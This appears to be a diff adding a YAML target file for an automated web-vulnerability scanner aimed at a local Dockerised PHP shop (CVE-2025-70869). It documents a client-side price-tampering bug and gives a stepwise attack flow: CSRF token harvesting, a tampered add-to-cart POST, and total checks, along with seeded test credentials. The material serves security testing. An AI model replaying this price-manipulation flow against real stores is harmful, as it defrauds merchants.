@@ -1,0 +1,96 @@
+# Target: Tomiwa-Ot/e-commerce (elv-repos datapoint, CVE-2025-70869).
+# Docker: compose project under <merchant>/docker, web container
+#   "ecommerce_tomiwa_web" on port 9097 (APP_PORT), MySQL "ecommerce_tomiwa_db".
+#   run:   ./.venv/bin/python run.py --target tomiwa-ecommerce --no-llm
+#
+# "Yem-Yem Supermarket" — a PHP 8.2 / MySQL 8.0 shop with clean-URL routing
+# (index.php front controller; routes like /login, /item, /cart). Unlike the
+# hammadshahir shop, CSRF IS validated server-side (CSRF::validateToken against
+# $_SESSION['csrf_token']), so every POST must carry a fresh per-session token
+# lifted from the preceding GET.
+#
+# Logic-bug surface: the add-to-cart handler (POST /item?id=N) copies the WHOLE
+# client-posted item into the session cart verbatim — including price AND
+# quantity — and never re-reads them from the products table:
+#     $_SESSION['cart'][$_POST['id']] = array('price'=>$_POST['price'],
+#                                              'quantity'=>$_POST['quantity'], ...)
+# The cart/checkout then totals price*quantity straight from that trusted blob,
+# so a client-chosen price (0, negative) yields a zero/negative order total.
+# Seeded account: 123@gmail.com / password (bcrypt, upserted on container start).
+name: "tomiwa-ecommerce"
+base_url: "http://localhost:9097"
+
+identities:
+  # The single acting identity. Login only establishes one stable PHPSESSID so
+  # the GET-for-CSRF, the add, and the totals read all share one server session
+  # (the cart lives in that session).
+  attacker: { email: "123@gmail.com", password: "password" }
+  # A second real account for bola/write_idor, registered through the app's
+  # own /register flow (not seeded data) -- email is this app's actual
+  # ownership key (order-details.php scopes by $_SESSION['email'], not a
+  # numeric id), but the generic differential/write-IDOR oracles need a
+  # non-null owner.user_id to run at all, so the `users.id` row this
+  # registration produced is declared directly (login/whoami return no JSON
+  # body on this app, so it can't be resolved at runtime).
+  victim: { email: "victim@test.local", password: "Victim123!", user_id: 11 }
+
+hints:
+  auth:
+    login_path: "/login"
+    method: "POST"
+    body_template: { email: "{email}", password: "{password}", login: "Login" }
+    body_format: "form"                 # PHP form login
+    session: "cookie"                   # auth via PHPSESSID Set-Cookie
+    csrf:                               # CSRF is enforced here (not cosmetic)
+      get_path: "/login"                # GET the login page first
+      input: "token"                    # read the hidden <input name="token">
+      field: "token"                    # resend it as the POST field "token"
+
+  # Stateful order flow — a black-box RECIPE discovered by probing the shop (not
+  # copied from any answer key). The engine drives it with value propagation:
+  # the `shop` step harvests a fresh CSRF token from the item page, the `add`
+  # step injects it with ${tok}. The flow_logic detector reads the step marked
+  # `mutable_field` and replays the flow with the unit price set to
+  # invariant-violating values; the `logic` oracle re-runs the honest baseline
+  # and the tampered flow live, and only confirms if the server ACCEPTED the
+  # tampered price and the resulting server-computed total is inconsistent or
+  # non-sensical (a zero / negative Sub Total and Total).
+  flows:
+    order:
+      # The cart is keyed by product id and the add handler OVERWRITES that slot,
+      # so this GET first clears product 19 (a no-op when absent) to make the
+      # honest baseline and the tampered replay each start from a clean slot.
+      - name: "reset_cart"
+        method: "GET"
+        path: "/cart-remove-item?id=19"
+        identity: "attacker"
+      - name: "shop"
+        method: "GET"
+        path: "/item?id=19"
+        identity: "attacker"
+        extract: { tok: "html_input:token" }    # fresh CSRF for the add step
+      - name: "add"
+        method: "POST"
+        path: "/item?id=19"                      # add-to-cart = POST /item?id={id}
+        form: true
+        identity: "attacker"
+        mutable_field: "price"                   # CLIENT-SUPPLIED unit price (the bug surface)
+        # price is posted by the browser and trusted by the server as the
+        # line-item price. The detector tampers it; the oracle checks whether the
+        # server-computed Sub Total / Total stay consistent and non-negative.
+        body:
+          cart: "Add to Cart"                    # submit marker ($_POST['cart'])
+          id: 19
+          title: "Fresh Produce, Baby Peeled Carrots, 1lb Bag"
+          price: 1.17                            # honest catalog price of product 19
+          description: "Baby peeled carrots, 1lb bag"
+          category: "Fresh Produce"
+          quantity: 1
+          image: "views/images/product.jpg"
+          token: "${tok}"
+      - name: "checkout"
+        method: "GET"
+        path: "/cart"                            # server-rendered Sub Total / Total
+        identity: "attacker"
+        observe: true
+        totals: true                             # the logic oracle reads these
